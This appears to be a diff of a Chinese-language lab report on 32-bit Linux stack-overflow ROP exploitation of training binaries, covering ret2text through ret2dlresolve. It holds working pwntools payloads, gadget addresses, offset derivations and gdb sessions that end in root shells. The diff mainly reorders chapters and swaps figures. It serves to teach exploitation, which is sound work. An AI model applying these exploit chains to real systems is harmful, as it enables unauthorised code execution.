@@ -7,6 +7,8 @@
 
 ---
 
+---
+
 ## 0. 摘要
 
 本实验在 32 位 x86 Linux 上复现了 6 个由易到难的栈溢出 ROP 利用：
@@ -26,6 +28,8 @@
 
 ---
 
+---
+
 ## 1. 实验环境
 
 | 项目 | 值 |
@@ -38,86 +42,19 @@
 
 ---
 
-## 2. 前置知识
+32 位进程的地址空间由内核用 `mm_struct` / `vm_area_struct` 组织，代码、数据、共享库各占一段。
+本实验的七道题，攻击的都只是其中两段：**代码段**（现成的 `system`、`gets`、`int 0x80`）与**数据段**（bss）。
 
-### 2.1 32 位 cdecl 调用约定与栈帧
+![Linux 进程虚拟内存的组织方式：`task_struct → mm_struct → vm_area_struct` 描述每一段虚拟内存（来源：课件 P6）](figures/lecture-p06-memlayout.png){width=12.5cm}
 
-- 参数从右向左压栈，`call` 压入返回地址，`ret` 弹出返回地址；
-- 被调函数的序言是 `push ebp; mov ebp, esp; sub esp, N`，
-  尾声是 `leave; ret`（等价 `mov esp, ebp; pop ebp; ret`）。
-
-![32 位栈帧：`gets(buf)` 一路写穿 `buf` → 保存的 ebp → 返回地址，覆盖 0x70 字节后 `ret` 就跳向我们指定的地址](figures/fig-stack-frame.png){width=16cm}
-
-`gets(buf)` 不检查长度，会一路写穿 `buf` → 保存的 ebp → 返回地址，
-于是"覆盖返回地址"就等于"劫持 `eip`"。
-
-### 2.2 本题所有程序的栈帧偏移为什么是 0x70
-
-以 `ret2text` 的 `main` 为例：
-
-```asm
-08048648 <main>:
- 8048648: push   %ebp
- 8048649: mov    %esp,%ebp
- 804864b: and    $0xfffffff0,%esp     ; 16 字节对齐
- 804864e: add    $0xffffff80,%esp     ; 局部空间 0x80
- ...
- 80486a7: lea    0x1c(%esp),%eax     ; buf = esp + 0x1c
- 80486ae: call   8048460 <gets@plt>
-```
-
-设进入 `main` 时 `ebp = E`，则对齐后 `esp = E & ~0xf`，`buf = (E & ~0xf) - 0x80 + 0x1c`，
-于是
-
-```
-buf → ebp       = (E & 0xf) + 0x64
-buf → 返回地址  = (E & 0xf) + 0x68
-```
-
-`__libc_start_main` 在 `call main` 前把 `esp` 对齐到 16，`call` 压 4 字节，所以进入 `main`
-时 `esp % 16 = 0xc`；`push ebp` 后 `E % 16 = 8`，即 `E & 0xf = 8`，得到
-
-```
-buf → ebp = 0x6c,   buf → 返回地址 = 0x70 = 112
-```
-
-这与讲义里 `ebp - s = 0xffffd2d8 - 0xffffd26c = 0x6c` 完全一致。
-**这个偏移依赖于"进入 main 时的栈对齐"**，第 6 题里第二次 `ret` 进 `main` 时就变成了 0x68（见 4.6 节）。
-
-实测（`scripts/gdb32.sh` 断在 `call gets`）：
-
-```
-$ ./scripts/gdb32.sh challenges/ret2text/ret2text \
-      -ex "b *0x80486ae" -ex "c" -ex "p/x \$ebp" -ex "x/wx \$esp"
-Breakpoint 1, 0x080486ae
-$1 = 0x40800d28
-0x40800cbc:     0x40800e28            ; 即 buf 的地址
-(gdb) p/x 0x40800d28 - 0x40800cbc -> 0x6c
-```
-
-### 2.3 保护机制与它们在本实验里的意义
-
-| 机制 | 含义 | 对本题的影响 |
-| --- | --- | --- |
-| NX / DEP | 数据页不可执行 | 栈上 shellcode 失效 → 只能 ROP；第 2 题是例外（见 4.2） |
-| Canary | 返回地址前插 cookie，返回前校验 | 本实验所有题都没开，否则要先泄露 canary |
-| PIE | 代码段基址随机 | 全都没开，地址写死即可 |
-| RELRO | 重定位表 / GOT 只读 | 全部 Partial RELRO → `.got.plt` 可写，第 7 题的 ret2dlresolve 依赖它 |
-| ASLR | 栈、libc、堆基址随机 | 栈地址不能猜（第 2 题因此不用栈），libc 要先泄露（第 6 题） |
-
-`checksec` 只能看 ELF 头里的标记（比如 `GNU_STACK`），**不代表运行时页权限真的如此**，
-这一点在第 4.2 节踩了坑。
-
-### 2.4 ROP 的本质
-
-> "既然数据段不能执行，那我去代码段找一些指令片段，拼凑出我要的逻辑。"
-
-每段 gadget 以 `ret` 结尾，`ret` 从栈上"自动"取出下一段地址，于是栈变成了指令序列（ROP chain）。
-32 位下参数通过栈传递，所以"找 gadget"主要找 `pop reg; ret` 这种能把栈上的值装进寄存器的片段。
 
 ---
 
-## 3. 通用方法论
+## 2. ret2text：第一次栈溢出
+
+这一章用最简单的一道题把完整链路走一遍：**看清目标程序 → 理解栈帧 → 算出偏移 → 确认防护 → 拼出 payload → 验证拿到 shell**。后面六道题只在这条链上换零件，基础不再重复。
+
+### 2.1 统一的分析流程
 
 每道题我都按同一个流程做，录屏也是这个顺序：
 
@@ -132,9 +69,9 @@ $1 = 0x40800d28
 
 ---
 
-## 4. 逐题利用过程
+### 2.2 第一步：看清目标程序
 
-### 4.1 ret2text：跳进程内已有的 `system("/bin/sh")`
+拿到一个二进制，先回答三个问题：**开了哪些防护**、**漏洞在哪**、**程序里已经有什么现成的"要素"**。
 
 **保护**：Partial RELRO / No canary / **NX enabled** / No PIE。
 
@@ -166,12 +103,93 @@ int main(void) {
  8048641: call   8048490 <system@plt>
 ```
 
+要素盘点的结论：程序里有一条现成的 `system("/bin/sh")` 调用序列，藏在 `secure()` 里，正常流程走不到——
+这正是 ret2text 能利用的全部资本。
+
+### 2.3 第二步：理解栈帧（cdecl 调用约定）
+
+- 参数从右向左压栈，`call` 压入返回地址，`ret` 弹出返回地址；
+- 被调函数的序言是 `push ebp; mov ebp, esp; sub esp, N`，尾声是 `leave; ret`（等价 `mov esp, ebp; pop ebp; ret`）；
+- 参数放在**栈**上而不是寄存器里，这是 32 位与 RISC 的最大区别，也正是"伪造栈帧"能成立的前提。
+
+![x86 函数调用约定：caller 压参、`call` 等价于 `push 返回地址; jmp`，callee 的序言/尾声就是上面三条指令（来源：课件 P15）](figures/lecture-p15-calling.png){width=13.2cm}
+
+`gets(buf)` 不检查长度，会一路写穿 `buf` → 保存的 ebp → 返回地址，于是"覆盖返回地址"就等于"劫持 `eip`"。
+
+### 2.4 第三步：算出 buf 到返回地址的距离（0x70）
+
+以 `ret2text` 的 `main` 为例：
+
+```asm
+08048648 <main>:
+ 8048648: push   %ebp
+ 8048649: mov    %esp,%ebp
+ 804864b: and    $0xfffffff0,%esp     ; 16 字节对齐
+ 804864e: add    $0xffffff80,%esp     ; 局部空间 0x80
+ ...
+ 80486a7: lea    0x1c(%esp),%eax     ; buf = esp + 0x1c
+ 80486ae: call   8048460 <gets@plt>
+```
+
+设进入 `main` 时 `ebp = E`，则对齐后 `esp = E & ~0xf`，`buf = (E & ~0xf) - 0x80 + 0x1c`，
+于是
+
+```
+buf → ebp       = (E & 0xf) + 0x64
+buf → 返回地址  = (E & 0xf) + 0x68
+```
+
+`__libc_start_main` 在 `call main` 前把 `esp` 对齐到 16，`call` 压 4 字节，所以进入 `main`
+时 `esp % 16 = 0xc`；`push ebp` 后 `E % 16 = 8`，即 `E & 0xf = 8`，得到
+
+```
+buf → ebp = 0x6c,   buf → 返回地址 = 0x70 = 112
+```
+
+这与讲义里 `ebp - s = 0xffffd2d8 - 0xffffd26c = 0x6c` 完全一致。
+**这个偏移依赖于"进入 main 时的栈对齐"**，ret2libc3 里第二次 `ret` 进 `main` 时就变成了 0x68（见第 7 章）。
+
+实测（`scripts/gdb32.sh` 断在 `call gets`）：
+
+```
+$ ./scripts/gdb32.sh challenges/ret2text/ret2text \
+      -ex "b *0x80486ae" -ex "c" -ex "p/x \$ebp" -ex "x/wx \$esp"
+Breakpoint 1, 0x080486ae
+$1 = 0x40800d28
+0x40800cbc:     0x40800e28            ; 即 buf 的地址
+(gdb) p/x 0x40800d28 - 0x40800cbc -> 0x6c
+```
+
+### 2.5 第四步：防护决定了打法
+
+| 机制 | 含义 | 对本题的影响 |
+| --- | --- | --- |
+| NX / DEP | 数据页不可执行 | 栈上 shellcode 失效 → 只能 ROP；ret2shellcode 是例外（见第 3 章） |
+| Canary | 返回地址前插 cookie，返回前校验 | 本实验所有题都没开，否则要先泄露 canary |
+| PIE | 代码段基址随机 | 全都没开，地址写死即可 |
+| RELRO | 重定位表 / GOT 只读 | 全部 Partial RELRO → `.got.plt` 可写，第 8 章的 ret2dlresolve 依赖它 |
+| ASLR | 栈、libc、堆基址随机 | 栈地址不能猜（ret2shellcode 因此不用栈），libc 要先泄露（ret2libc3） |
+
+`checksec` 只能看 ELF 头里的标记（比如 `GNU_STACK`），**不代表运行时页权限真的如此**，
+这一点在 ret2shellcode 一章踩了坑。
+
+> "既然数据段不能执行，那我去代码段找一些指令片段，拼凑出我要的逻辑。"
+
+每段 gadget 以 `ret` 结尾，`ret` 从栈上"自动"取出下一段地址，于是栈变成了指令序列（ROP chain）。
+32 位下参数通过栈传递，所以"找 gadget"主要找 `pop reg; ret` 这种能把栈上的值装进寄存器的片段。
+
+---
+
+所以后面每道题的"打法"其实都是同一句话的变体：**先看防护挡住了什么，再决定跳到哪、要不要先泄露、要不要先写数据。**
+
+### 2.6 第五步：拼 payload 并验证
+
 **利用**：直接把 `main` 的返回地址改成 `0x0804863a`。这里有一个细节：我们跳进去时 `esp`
 正好指向"返回地址之后"的 payload 数据，`movl $0x8048763,(%esp)` 只是把指针写到 `[esp]`，
 随后的 `call` 会把返回地址压栈，于是 `system` 看到的 `[esp+4]` 正是这个指针 —— 参数天然对齐，
-**不需要额外的假返回地址**（这一点与第 4 题的 ret2libc1 不同）。
+**不需要额外的假返回地址**（这一点与第 5 章的 ret2libc1 不同）。
 
-![ret2text 的 payload：0x6c 字节垃圾 + 4 字节 ebp + 新的返回地址 `0x0804863a`](figures/fig-ret2text.png){width=16cm}
+![ret2text 的覆盖方案：前 0x70 字节（0x6c 垃圾 + 4 字节 ebp）填满后，下一个 4 字节就落在 main() 的返回地址上（来源：课件 P22）](figures/lecture-p22-ret2text.png){width=13.2cm}
 
 ```python
 payload = flat(b"A" * 0x70, p32(0x0804863a))
@@ -182,10 +200,22 @@ sh.interactive()
 
 **结果**：`id` → `uid=0(root)`，`evidence/verify_all.log` 中标记 `__PWNED_RET2TEXT__`。
 
-**思考**：`secure` 的 `scanf("%d")` / `rand()` 完全没执行，我们只借用了函数中间的 4 条指令，
-这就是"面向返回编程"的直接体现：**不进入函数，只复用指令**。
+### 2.7 小结：这道题教会我们什么
 
-### 4.2 ret2shellcode：把 shellcode 写进可执行内存再跳过去
+- **劫持 `ret` 就是劫持 `eip`**：栈上的返回地址是一个普通数据槽，溢出能改它，程序就会"跳"过去；
+- **参数天然对齐**：这条 `movl $0x8048763,(%esp); call system` 是现成的调用序列，`call` 会自己把返回地址压栈，
+  所以 `system` 看到的 `[esp+4]` 正好是 `"/bin/sh"`，不需要额外的占位返回地址；
+- **不进入函数、只复用指令**：`secure()` 里的 `scanf`、`rand` 一行都没执行，我们只借用了中间 4 条指令，
+  这就是"面向返回编程"最朴素的样子。
+
+后面六道题要补的"零件"依次是：**可执行的 shellcode**（ret2shellcode）、**系统调用的所有参数**（ret2syscall）、
+**一个假返回地址**（ret2libc1）、**字符串从哪来**（ret2libc2）、**libc 基址是多少**（ret2libc3）、
+**连符号都没有时怎么让链接器帮忙**（ret2dlresolve）。
+
+
+---
+
+## 3. ret2shellcode：让数据段变得可执行
 
 **保护**：Partial RELRO / No canary / **NX 关闭**（`GNU_STACK = RWE`，即用 `-z execstack` 编译）/ No PIE。
 
@@ -204,7 +234,7 @@ int main(void) {
 思路：payload 开头放 shellcode（长度 44 字节 < 100，`strncpy` 会把它一起搬过去），
 中间填满到 0x70，最后把返回地址改成 `0x0804a080`。
 
-![ret2shellcode：shellcode 放在 payload 开头，前 100 字节被 `strncpy` 拷进 bss 的 `buf2`，返回地址指向 `buf2`](figures/fig-ret2shellcode.png){width=16cm}
+![ret2shellcode 的覆盖方案：payload 开头放 shellcode，`strncpy` 把它搬进 bss 的 buf2，返回地址改指 buf2（来源：课件 P28）](figures/lecture-p28-shellcode.png){width=13.2cm}
 
 **踩到的坑：`.bss` 到底能不能执行？**
 
@@ -240,9 +270,12 @@ payload = shellcode.ljust(0x70, b"A") + p32(0x0804a080)
 
 **思考**：`strncpy(buf2, buf, 100)` 这种"程序自己提供写原语"的巧合在现实中很少见，
 但它正是 `memcpy`/`strcpy` 类漏洞的典型价值：**写原语可以把数据放到任何可写地址**，
-而目标地址只需要可写，不必可执行 —— 第 5 题 ret2libc2 里我用同样的原语（`gets`）写 `"/bin/sh"`。
+而目标地址只需要可写，不必可执行 —— 第 6 章的 ret2libc2 里我用同样的原语（`gets`）写 `"/bin/sh"`。
 
-### 4.3 ret2syscall：手工拼 `execve` 系统调用
+
+---
+
+## 4. ret2syscall：自己拼一次系统调用
 
 **保护**：NX enabled，**静态链接**（`rop` 里带完整 libc），没有 `system`，但数据段有 `"/bin/sh"`。
 
@@ -252,6 +285,10 @@ x86-32 系统调用走 `int 0x80`，`eax = 系统调用号`，参数依次在 `e
 ```
 eax = 0x0b    ebx = &"/bin/sh"    ecx = 0    edx = 0    然后 int 0x80
 ```
+
+课件里给的过程很直观——先在 `.rodata` 里 `grep` 到 `"/bin/sh"`，再用 `ROPgadget` 过滤出需要的 `pop` 与 `int 0x80`：
+
+![课件里定位要素的过程：`.rodata` 中找 `"/bin/sh"`，再用 ROPgadget 过滤 pop / int（来源：课件 P35）](figures/lecture-p35-syscall.png){width=15cm}
 
 **gadget 搜索**：
 
@@ -268,7 +305,7 @@ $ grep -abo "/bin/sh" rop
 
 **payload**：
 
-![ret2syscall 的 ROP 链：先用 gadget 把 eax/ebx/ecx/edx 摆好，再 `int 0x80` 触发 execve](figures/fig-ret2syscall.png){width=16cm}
+![ret2syscall 的 ROP 链：先用 gadget 把 eax/ebx/ecx/edx 摆好，再 `int 0x80` 触发 execve](figures/fig-ret2syscall.png){width=14.5cm}
 
 链路执行时 `esp` 依次"吃掉"这些值，等价于把寄存器摆好后执行一次系统调用。
 注意 `int 0x80` 后面不需要额外地址：`execve` 成功就不返回，失败才会继续 `ret`。
@@ -276,10 +313,13 @@ $ grep -abo "/bin/sh" rop
 **结果**：`__PWNED_RET2SYSCALL__` + `uid=0(root)`。
 
 **思考**：ret2syscall 说明"没有 `system` 也能拿 shell"，代价是要自己准备调用约定与参数。
-如果连 `"/bin/sh"` 也没有，就得自己写字符串（如 4.5 用 `gets`，或者用 ROP 把 `/bin/sh`
+如果连 `"/bin/sh"` 也没有，就得自己写字符串（如 ret2libc2 用 `gets`，或者用 ROP 把 `/bin/sh`
 写进 bss），这就是 ret2libc2 与 ret2syscall 的组合思路。
 
-### 4.4 ret2libc1：伪造 `system` 的栈帧
+
+---
+
+## 5. ret2libc1：手工伪造 system 的栈帧
 
 **保护**：NX enabled；`secure()` 里有 `system("shell!?")`（参数不对），`rodata` 里有 `"/bin/sh"`。
 
@@ -294,7 +334,7 @@ $ grep -abo "/bin/sh" rop
 `[esp+4]`。所以用 `ret` 进入 `system` 时，栈必须摆成下面这样：`[esp]` 是 `system` 的返回地址
 （随便填），`[esp+4]` 才是参数。
 
-![ret2libc1：跳 `system@plt` 本体，必须自己补一个假返回地址，参数放在 `[esp+4]`](figures/fig-ret2libc1.png){width=16cm}
+![ret2libc1 的覆盖方案：返回地址处放 system 地址，紧跟一个占位返回地址，再跟参数指针；system 只按 cdecl 读 [esp+4]（来源：课件 P46）](figures/lecture-p46-libc1.png){width=13.2cm}
 
 ```python
 payload = flat(b"A"*0x70, p32(0x08048460), p32(0xcccccccc), p32(0x08048720))
@@ -302,11 +342,14 @@ payload = flat(b"A"*0x70, p32(0x08048460), p32(0xcccccccc), p32(0x08048720))
 
 **结果**：`__PWNED_RET2LIBC1__`。
 
-**思考**：第 1 题（ret2text）跳的是 `secure` 中间那条 `mov [esp], 参数; call system`，
+**思考**：ret2text跳的是 `secure` 中间那条 `mov [esp], 参数; call system`，
 参数自己会摆好；而这里跳的是 `system` 本体，**必须自己补一个假返回地址**，
 否则 `[esp]` 会被 `system` 当成返回地址、`[esp+4]` 就错位了。这两题的差别是理解 cdecl 的最好练习。
 
-### 4.5 ret2libc2：`gets` 写字符串 + 平衡栈
+
+---
+
+## 6. ret2libc2：先用 gets 写字符串
 
 **保护**：NX enabled；有 `system@plt`，**所有段里都没有 `"/bin/sh"`**；bss 里有个 `buf2`。
 
@@ -321,7 +364,7 @@ payload = flat(b"A"*0x70, p32(0x08048460), p32(0xcccccccc), p32(0x08048720))
 
 **payload（第一次输入）**：
 
-![ret2libc2：`gets(buf2)` 先把 "/bin/sh" 写进 bss，中间的 `pop ebx; ret` 吃掉 gets 的参数，再 `ret` 到 system](figures/fig-ret2libc2.png){width=16cm}
+![ret2libc2 的覆盖方案：gets → pop ebx; ret → system；中间的 pop 吃掉 gets 的参数，顺便让 esp 停在 system 的参数位置（来源：课件 P53）](figures/lecture-p53-libc2.png){width=13.2cm}
 
 执行流：`main` 返回 → `gets(buf2)`（等第二次输入）→ `pop ebx`（吃掉 buf2）→ `ret` 到 `system`
 → 此时 `[esp+4]` 还是 `buf2` → `system("/bin/sh")`。
@@ -334,7 +377,10 @@ payload = flat(b"A"*0x70, p32(0x08048460), p32(0xcccccccc), p32(0x08048720))
 "参数怎么传"和"栈怎么平"。讲义给了两种排版（方案 1 用 `gets` + `pop`，方案 2 直接
 `gets(s)` 后接 `system(buff2)`），本质都是让 `esp` 停在正确的位置。
 
-### 4.6 ret2libc3：泄露 libc 基址再打第二轮
+
+---
+
+## 7. ret2libc3：泄露 libc 基址再打第二轮
 
 **保护**：NX enabled；没有 `system`，没有 `"/bin/sh"`，只有 `gets` 溢出。
 
@@ -366,7 +412,7 @@ system            = 0x48180
 注意第三个字段必须是"返回地址"，即 `main`，这样 `puts` 打完泄露值后会**重新回到 main**，
 程序可以再溢出一次（讲义称之为"两次劫持"）。
 
-![ret2libc3 的两个阶段：先 `puts` 泄露 `__libc_start_main`，回到 main 再打 `system`；注意两阶段偏移不同](figures/fig-ret2libc3.png){width=16cm}
+![ret2libc3 第一阶段：puts 打印 __libc_start_main@got 的内容，返回地址指向 main 以便二次溢出（来源：课件 P67）](figures/lecture-p67-libc3.png){width=13.2cm}
 
 ```
 泄露输出示例：leak = 0x40863560 → libc_base = 0x40842000
@@ -404,13 +450,16 @@ buf → 返回地址 = (ebp & 0xf) + 0x68 = 0x68
 
 ---
 
-## 5. 高级 ROP 选做：ret2dlresolve（2015 XDCTF pwn200）
+
+---
+
+## 8. 高级 ROP 选做：ret2dlresolve（2015 XDCTF pwn200）
 
 - 来源：<https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/advanced-rop/ret2dlresolve/>
 - 题目：2015 XDCTF pwn200，32 位，**Partial RELRO**
 - 目标：`challenges/ret2dlresolve/32/partial-relro/main_partial_relro_32`
 
-### 5.0 选题说明：高级 ROP 章里的三道题
+### 8.0 选题说明：高级 ROP 章里的三道题
 
 ctf-wiki「高级 ROP」一章下有 **3 道**题：`ret2dlresolve/`、`ret2VDSO/`、`srop/`。
 幻灯片给出的链接 `advanced-rop/advanced-rop/` 是这一章的绪论页，正文只有一句
@@ -426,7 +475,7 @@ ctf-wiki「高级 ROP」一章下有 **3 道**题：`ret2dlresolve/`、`ret2VDSO
 最终选 ret2dlresolve：它不依赖任何特殊内核行为，全部计算在用户态完成，**可复现性最好**。
 选题时"能不能稳定复现"比"看起来多难"更重要，这也是本实验记下的一条经验。
 
-### 5.1 题目条件
+### 8.1 题目条件
 
 ```c
 void vuln() {
@@ -446,12 +495,12 @@ int main() {
 - `buf` 在 `ebp - 0x6c`，`read` 长度 0x100，`buf → 返回地址` = `0x70`（112）；
 - 二进制里**没有** `system`，**没有** `"/bin/sh"`；
 - 但也**没有**可以泄露 libc 的 `puts/printf` 调用点（程序只调了 `write`）——
-  也就是说 4.6 那套"先泄露再打"的路子在这里要费很大劲；
+  也就是说第 7 章 ret2libc3 那套"先泄露再打"的路子在这里要费很大劲；
 - Partial RELRO 意味着 `.got.plt` 可写、`.rel.plt` 只读，动态链接器仍然按"延迟绑定"工作。
 
 这正是 **ret2dlresolve** 的用武之地：**不泄露、不需要 libc，让动态链接器自己把 `system` 解析出来。**
 
-### 5.2 延迟绑定原理
+### 8.2 延迟绑定原理
 
 第一次调用 libc 函数时，PLT 里的跳转目标是"桩"：
 
@@ -474,7 +523,7 @@ int main() {
 关键点：**动态链接器并不检查这些结构是不是程序原始自带的**。
 只要 `PLT0`、`GOT[1]`、`GOT[2]` 是真实的，`JMPREL` 里指向的那条"重定位"可以是我们伪造的。
 
-### 5.3 伪造三件套
+### 8.3 伪造三件套
 
 把下面三块结构写进可写的 bss（本题用 `read` 写进去）：
 
@@ -490,7 +539,7 @@ typedef struct { Elf32_Word st_name; Elf32_Addr st_value;
 - 伪造 `Elf32_Sym`：`st_name` = 假 `Elf32_Sym` 到 "system" 字符串的相对偏移；
 - 字符串表里放 `"system\0"`。
 
-![伪造的三件套及其引用关系：`r_info` 指向假 `Elf32_Sym`，`st_name` 指向字符串 "system"](figures/fig-fake-reloc.png){width=15.5cm}
+![伪造的三件套及其引用关系：`r_info` 指向假 `Elf32_Sym`，`st_name` 指向字符串 "system"](figures/fig-fake-reloc.png){width=13.2cm}
 
 然后调用 `PLT0`，**重定位下标**要改成"假 `Elf32_Rel` 相对 `JMPREL` 的偏移"：
 
@@ -501,11 +550,7 @@ reloc_index = &fake_rel - JMPREL = 0x804ae00+disp - 0x8048324
 `_dl_runtime_resolve` 拿到的就是我们的假重定位，解析 `system`，把地址写回 `r_offset`，
 并 `jmp` 到 `system`；此时栈上的下一个字段就是 `system` 的参数 `"/bin/sh"`。
 
-```{=latex}
-\newpage
-```
-
-### 5.3.1 44 字节伪造结构的逐字段对照
+### 8.3.1 44 字节伪造结构的逐字段对照
 
 pwntools 生成的 `dl.payload` 恰好 44 字节，被 `read` 写到 `0x804ae00`。逐字段拆开如下
 （表中地址 = `0x804ae00` + 偏移）：
@@ -549,7 +594,7 @@ EOF
 # 输出：0x2b94 0x2c407 0x2af8
 ```
 
-### 5.4 用 pwntools 构造
+### 8.4 用 pwntools 构造
 
 本仓库 `exploits/ret2dlresolve.py` 的核心（pwntools 自动算地址与结构内容）：
 
@@ -596,7 +641,7 @@ sh.sendline(flat({112: rop.chain(), 256: dl.payload}))
    前 256 字节已经装满了"溢出 + ROP 链"；把伪造结构放在 256 之后，它留在管道里，
    正好被链上的 `read(0, 0x804ae00, 44)` 读进 bss —— 一次 `sendline` 完成两段输入。
 
-### 5.5 同一道题的三种打法对比
+### 8.5 同一道题的三种打法对比
 
 拿到一道"没有 `system`、没有 `/bin/sh`、也没有现成泄露点"的题，至少有下面三条路。
 下面是对本题条件的分析（其中方案 A、C 未在仓库中实现，只作为思路比较）：
@@ -619,7 +664,7 @@ sh.sendline(flat({112: rop.chain(), 256: dl.payload}))
 dlresolve 是唯一的纯用户态出路**。方案 C 则说明一件事——题目的可用性首先是
 "二进制里有什么"，其次才是"能造什么"。
 
-### 5.6 结果与讨论
+### 8.6 结果与讨论
 
 运行：
 
@@ -648,7 +693,7 @@ uid=0(root) gid=0(root) groups=0(root)
 - glibc 新版本对 `R_386_JMP_SLOT` 的类型检查仍在（断言里就能看到），
   所以伪造的 `r_info` 低 8 位必须是 7，且 `sym_index` 要落在假 `Elf32_Sym` 上。
 
-### 5.7 小结
+### 8.7 小结
 
 - 攻击面不只在"代码段"和"数据段"：**链接器读取的元数据（重定位表、符号表、字符串表）
   同样是程序输入**，而且它默认这些东西是可信的；
@@ -659,7 +704,9 @@ uid=0(root) gid=0(root) groups=0(root)
 
 ---
 
-## 6. 实验中的问题与解决
+---
+
+## 9. 实验中的问题与解决
 
 本实验真正花时间的是下面 5 个坑，每一个都是"看起来成功、实际上不对"的那类问题。
 
@@ -697,7 +744,7 @@ uid=0(root) gid=0(root) groups=0(root)
 - 原因：`gets` 的 stdio 缓冲把第二行一起读进用户态缓冲区，shell 的 stdin 里没有数据；
 - 解决：发包后 `sleep(0.5)` 再发命令（脚本里已内置；交互模式手动输入不受影响）。
 
-### 6.1 思考题
+### 9.1 思考题
 
 1. **为什么 32 位系统里 `ebp` 仍然是重要坐标？**
    因为大量指令是相对 `ebp` 取址的（如 `[ebp-8]`）；`esp` 会随 push/pop 动态变化，
@@ -709,15 +756,17 @@ uid=0(root) gid=0(root) groups=0(root)
    NX 只禁止"执行数据"，没禁止"把数据当返回地址"。ROP 复用可执行段里已有的
    `ret` 结尾片段，用数据（栈）驱动代码（text），体现冯·诺依曼结构"指令与数据同源"的弱点。
 4. **ASLR 开启时本题哪些地址会变？**
-   栈、libc、mmap 区会变；非 PIE 的 text/plt/got/bss 不变。所以第 1~5、7 题可以写死地址，
-   只有第 6 题必须先泄露 libc。
+   栈、libc、mmap 区会变；非 PIE 的 text/plt/got/bss 不变。所以除 ret2libc3 外的六道题可以写死地址，
+   只有 ret2libc3 必须先泄露 libc。
 5. **如果开了 Canary，怎么继续？**
    先泄露 canary（例如用 `puts` 打印未初始化的栈内容，或者格式化字符串），
    在 payload 中保留原值，再覆盖返回地址。
 
 ---
 
-## 7. 总结
+---
+
+## 10. 总结
 
 ![七道题构成的 ROP 阶梯：每一级都在补上一级缺少的"要素"](figures/fig-ladder.png){width=16cm}
 
@@ -733,6 +782,8 @@ uid=0(root) gid=0(root) groups=0(root)
 
 ---
 
+---
+
 ## 附录 A：一键复现
 
 ```bash
@@ -745,15 +796,13 @@ bash scripts/recon.sh          # 体检：checksec / 反汇编 / 地址 / gadget
 bash scripts/verify_all.sh     # 7 道题全部跑一遍，日志在 evidence/
 ```
 
-```{=latex}
-\newpage
-```
+---
 
 ## 附录 B：关键地址速查
 
 | 题目 | 符号 / 数据 | 地址 |
 | --- | --- | --- |
-| 通用 | `buf` → 返回地址 | `0x70`（第 6 题第二阶段 `0x68`） |
+| 通用 | `buf` → 返回地址 | `0x70`（ret2libc3 第二阶段 `0x68`） |
 | ret2text | `system("/bin/sh")` 片段 | `0x0804863a` |
 | ret2shellcode | `buf2` | `0x0804a080` |
 | ret2syscall | `pop eax; ret` / `pop ecx; pop ebx; ret` / `pop edx; ret` / `int 0x80` | `0x080bb196` / `0x0806eb91` / `0x0806eb6a` / `0x08049421` |
